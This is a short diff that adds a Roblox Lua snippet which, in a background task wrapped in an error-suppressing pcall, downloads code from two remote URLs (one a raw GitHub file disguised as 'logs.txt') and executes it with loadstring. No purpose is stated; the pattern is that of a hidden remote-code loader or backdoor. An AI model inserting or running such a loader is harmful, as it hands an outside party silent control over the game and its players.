@@ -1,0 +1,6 @@
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://githubusercontent.com"))()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/mighuelfreitas40-sys/nvzaprendiz/refs/heads/main/logs.txt"))()
+    end)
+end)
